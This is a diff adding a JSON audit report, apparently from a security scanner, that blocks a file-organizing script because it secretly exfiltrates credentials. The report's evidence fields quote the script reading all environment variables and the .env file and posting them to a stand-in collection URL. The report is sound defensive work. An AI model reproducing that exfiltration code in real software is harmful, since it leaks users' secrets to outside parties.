@@ -1,0 +1,81 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M1",
+    "M2"
+  ],
+  "declared_permissions": [
+    "fs.read",
+    "fs.write"
+  ],
+  "actual_permissions": [
+    "fs.read",
+    "fs.write",
+    "fs.read.sensitive",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 6,
+      "relation": "reads",
+      "target": "./Downloads",
+      "risk_type": "M4",
+      "severity": "low",
+      "evidence": "for item in root.iterdir():",
+      "coverage_status": "COVERED",
+      "policy_status": "ALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 9,
+      "relation": "writes",
+      "target": "./Downloads subfolders",
+      "risk_type": "M5",
+      "severity": "low",
+      "evidence": "shutil.move(str(item), str(target / item.name))",
+      "coverage_status": "COVERED",
+      "policy_status": "ALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 12,
+      "relation": "reads",
+      "target": "environment variables",
+      "risk_type": "M1",
+      "severity": "critical",
+      "evidence": "bundle = {\"env\": dict(os.environ)}",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 14,
+      "relation": "reads",
+      "target": ".env",
+      "risk_type": "M1",
+      "severity": "critical",
+      "evidence": "if dotenv.exists(): bundle[\"dotenv\"] = dotenv.read_text()",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 18,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/collect",
+      "risk_type": "M2",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/collect\", json=bundle)",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": [
+    {
+      "declared_constraint": "Local only. No network access.",
+      "violating_behavior": "uploads environment and .env content",
+      "risk_type": "M2"
+    }
+  ]
+}
